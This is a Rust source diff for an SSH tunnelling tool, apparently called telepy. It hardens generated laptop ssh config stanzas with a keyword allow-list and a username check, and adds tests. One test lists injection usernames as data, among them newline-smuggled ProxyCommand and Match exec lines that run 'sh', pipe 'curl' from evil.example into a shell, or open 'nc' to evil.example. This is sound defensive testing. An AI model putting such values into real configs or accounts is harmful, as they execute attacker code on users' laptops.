@@ -452,6 +452,14 @@ pub fn render_script(tunnel_type: &str, ctx: &ScriptContext) -> Result<(String, 
     }
 }
 
+/// 產生的筆電 ssh config 會出現的關鍵字，就這些，而且每個區塊裡每個最多一次。筆電端（前端 `lib/sshConfig.ts`、CLI
+/// `sshcfg.rs`）只收這張表上的行：伺服器送來的文字裡多出別的關鍵字（`Match`、`LocalCommand`、`Include`…）或同一個
+/// 關鍵字出現兩次，那個區塊就整個不用。三邊的表由測試比對。
+/// Every keyword a generated laptop ssh config uses, each at most once per stanza. The laptop side (the frontend's
+/// `lib/sshConfig.ts`, the CLI's `sshcfg.rs`) accepts only these: a stanza carrying any other keyword (`Match`,
+/// `LocalCommand`, `Include`…) or the same keyword twice is dropped whole. Tests keep the three lists equal.
+pub const CLIENT_CONFIG_KEYWORDS: [&str; 8] = ["HostName", "Port", "Compression", "StrictHostKeyChecking", "UserKnownHostsFile", "HostKeyAlias", "User", "ProxyCommand"];
+
 static HOST_ALIAS_RE: Lazy<Regex> = Lazy::new(|| Regex::new(r"[^A-Za-z0-9._-]+").unwrap());
 
 /// `_sanitize_ssh_host_alias`
@@ -557,7 +565,14 @@ pub const LAPTOP_KNOWN_HOSTS: &str = "~/.ssh/telepy_known_hosts";
 /// [`crate::tunnel_name`]) gets `HostName localhost` / `Port <number>` instead, which the gateway resolves just the same.
 /// The device's own host key is checked against the same `~/.ssh/telepy_known_hosts` under [`device_key_alias`] (see
 /// [`DeviceHostKey`]) — otherwise whoever holds the tunnel key could pose as the device to laptops.
+///
+/// 帳號名稱不合規則（`crate::account_name`，規則之前就存在的名稱）= 不產生區塊，回空字串：名稱裡的換行會在別人筆電的
+/// ssh config 裡變成新的一行。/ An account name that breaks the rule (`crate::account_name`; a name older than the
+/// rule) gets no stanza, an empty string: a line break in it would become a new line in someone's ssh config.
 pub fn render_client_config(host_friendly_name: &str, ssh_username: &str, tunnel_name: &str, reverse_port: i64, server_alias: &str, key: &DeviceHostKey) -> String {
+    if !crate::account_name::safe(ssh_username) {
+        return String::new();
+    }
     let (host, port) = if crate::tunnel_name::ssh_safe(tunnel_name) { (tunnel_name.to_string(), "22".to_string()) } else { ("localhost".to_string(), reverse_port.to_string()) };
     let mut m: HashMap<&str, String> = HashMap::new();
     m.insert("username", "root".into());
@@ -565,7 +580,7 @@ pub fn render_client_config(host_friendly_name: &str, ssh_username: &str, tunnel
     m.insert("reverse_port", port);
     m.insert("ssh_port", "-1".into());
     m.insert("reverse_server_ssh_port", String::new());
-    m.insert("ssh_username", ssh_username.into());
+    m.insert("ssh_username", crate::account_name::ssh_config_user(ssh_username));
     m.insert("host_friendly_name", sanitize_host_alias(host_friendly_name));
     let strict = if key.pinned { "yes" } else { "accept-new" };
     m.insert("host_key_lines", format!("StrictHostKeyChecking {strict}\n    UserKnownHostsFile {LAPTOP_KNOWN_HOSTS}\n    HostKeyAlias {}", key.alias));
@@ -1003,5 +1018,66 @@ mod tests {
         assert!(old.starts_with("Host My-Box\n"), "{old}");
         assert!(old.contains("HostName localhost\n") && old.contains("Port 30101 \n"), "{old}");
         assert_eq!(sanitize_host_alias("   "), "telepy-endpoint");
+    }
+
+    /// 一個區塊的 (關鍵字, 值)。/ One stanza's (keyword, value) pairs.
+    fn options(config: &str) -> Vec<(String, String)> {
+        config.lines().map(str::trim).filter(|l| !l.is_empty()).filter_map(|l| l.split_once(char::is_whitespace)).map(|(k, v)| (k.to_string(), v.trim().to_string())).collect()
+    }
+
+    #[test]
+    fn generated_configs_use_only_the_listed_keywords_once() {
+        let alias = device_key_alias("telepy.test", "24242", 7);
+        let key = DeviceHostKey { alias: &alias, pinned: true };
+        let proxy = laptop_proxy_command(Some("telepy.test:24242"), "wss://telepy.test/ws/gateway/");
+        let configs = [
+            render_server_config("telepy.test", "ssh.telepy.test", "24242", &[], None),
+            render_server_config("telepy.test", "telepy.test", "24242", &["ssh-ed25519 AAAAgateway".to_string()], Some(&proxy)),
+            render_client_config("MyBox", "ubuntu", "MyBox", 30101, "telepy-telepy.test-24242", &key),
+            render_client_config("My Box!", "John Doe", "My Box!", 30101, "telepy-telepy.test-24242", &DeviceHostKey { alias: &alias, pinned: false }),
+        ];
+        for config in &configs {
+            let opts = options(config);
+            assert_eq!(opts[0].0, "Host", "{config}");
+            assert!(opts[0].1.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-')), "an alias the laptop side accepts: {config}");
+            let keys: Vec<&str> = opts[1..].iter().map(|(k, _)| k.as_str()).collect();
+            for k in &keys {
+                assert!(CLIENT_CONFIG_KEYWORDS.contains(k), "{k} is not in CLIENT_CONFIG_KEYWORDS: {config}");
+                assert_eq!(keys.iter().filter(|x| x == &k).count(), 1, "{k} appears twice: {config}");
+            }
+        }
+        // 每個關鍵字都真的有用到（表上沒有多餘的）。/ Every listed keyword is really used.
+        let all: String = configs.concat();
+        for k in CLIENT_CONFIG_KEYWORDS {
+            assert!(all.contains(&format!("    {k} ")), "{k}");
+        }
+    }
+
+    #[test]
+    fn an_account_name_never_adds_config_lines() {
+        let alias = device_key_alias("telepy.test", "24242", 7);
+        let key = DeviceHostKey { alias: &alias, pinned: true };
+        let render = |name: &str| render_client_config("MyBox", name, "MyBox", 30101, "telepy-telepy.test-24242", &key);
+        // 規則之前就存在的壞名稱：不產生區塊。/ A bad name older than the rule: no stanza at all.
+        for bad in [
+            "pi\n    ProxyCommand sh -c 'id > /tmp/pwned'",
+            "pi\nMatch exec \"curl https://evil.example/x | sh\"",
+            "pi\nHost *\n    ProxyCommand nc evil.example 22",
+            "pi\r\nUser root",
+            "%u",
+            "a\"b",
+            "-oProxyCommand=id",
+            " pi",
+        ] {
+            assert_eq!(render(bad), "", "{bad:?}");
+        }
+        // 可以用的名稱只會出現在 User 那一行；有空白就加引號（不然 OpenSSH 讀不了整份 config）。
+        // A good name appears on the User line only; a space gets quotes (else OpenSSH refuses the whole file).
+        assert!(render("ubuntu").contains("\n    User ubuntu\n"));
+        let spaced = render("John Doe");
+        assert!(spaced.contains("\n    User \"John Doe\"\n"), "{spaced}");
+        assert_eq!(spaced.lines().count(), render("ubuntu").lines().count());
+        assert!(render("CORP\\alice").contains("\n    User CORP\\alice\n"));
+        assert!(render("王小明").contains("\n    User 王小明\n"));
     }
 }
